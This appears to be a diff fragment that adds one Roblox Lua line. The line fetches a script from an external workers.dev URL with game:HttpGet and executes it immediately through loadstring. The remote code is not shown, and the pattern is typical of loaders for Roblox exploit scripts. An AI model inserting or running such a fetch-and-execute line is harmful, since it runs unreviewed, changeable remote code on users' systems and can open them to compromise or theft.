@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://motion.motioncore.workers.dev"))()
